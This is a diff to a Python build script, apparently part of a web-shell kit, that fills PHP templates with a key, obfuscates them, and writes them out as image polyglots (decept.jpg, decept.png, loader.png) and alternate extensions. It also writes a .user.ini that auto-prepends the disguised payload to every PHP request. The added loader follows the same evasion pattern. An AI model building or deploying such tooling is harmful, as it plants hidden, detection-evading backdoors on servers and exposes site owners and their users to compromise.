@@ -75,15 +75,22 @@ def obfuscate(code: str) -> tuple[str, dict]:
     return obfuscate_php(code)
 
 
+def _fill(template: str, key: str) -> str:
+    common = (HERE / "common.php.inc").read_text()
+    if common.startswith("<?php"):
+        common = common.split("\n", 1)[1]
+    code = template.replace("%COMMON%", common)
+    for i in range(4):
+        code = code.replace(f"%K{i + 1}%", key[i * 16:(i + 1) * 16])
+    assert "%K" not in code and "%COMMON%" not in code
+    return code
+
+
 def build(key_hex: str | None = None, obf: bool = True) -> dict:
     key = key_hex or secrets.token_hex(32)
     if len(key) != 64:
         raise ValueError("kunci harus 64 karakter hex (32 byte)")
-    tpl = (HERE / "decept.php.tpl").read_text()
-    code = tpl
-    for i in range(4):
-        code = code.replace(f"%K{i + 1}%", key[i * 16:(i + 1) * 16])
-    assert "%K" not in code
+    code = _fill((HERE / "decept.php.tpl").read_text(), key)
     before = score(code)
     stats: dict = {}
     if obf:
@@ -97,6 +104,13 @@ def build(key_hex: str | None = None, obf: bool = True) -> dict:
     (HERE / "decept.jpg").write_bytes(GIF_PREFIX + code.encode())
     (HERE / "decept.png").write_bytes(png_polyglot(code))
 
+    ldr = _fill((HERE / "loader.php.tpl").read_text(), key)
+    if obf:
+        ldr, _ = obfuscate_php(ldr)
+    (HERE / "loader.php").write_text(ldr)
+    (HERE / "loader.phtml").write_text(ldr)
+    (HERE / "loader.png").write_bytes(png_polyglot(ldr))
+
     key_file = HERE / "decept.key"
     key_file.write_text(key + "\n")
     key_file.chmod(0o600)
@@ -108,7 +122,8 @@ def build(key_hex: str | None = None, obf: bool = True) -> dict:
     (HERE / ".user.ini").write_text("auto_prepend_file=decept.jpg\n")
     return {"key": key, "before": before, "after": after, "stats": stats,
             "files": ["decept.php", *[f"decept.{e}" for e in VARIANTS], "decept.jpg",
-                      "decept.png", "decept.key", ".htaccess", ".user.ini"]}
+                      "decept.png", "loader.php", "loader.phtml", "loader.png",
+                      "decept.key", ".htaccess", ".user.ini"]}
 
 
 def main() -> int:
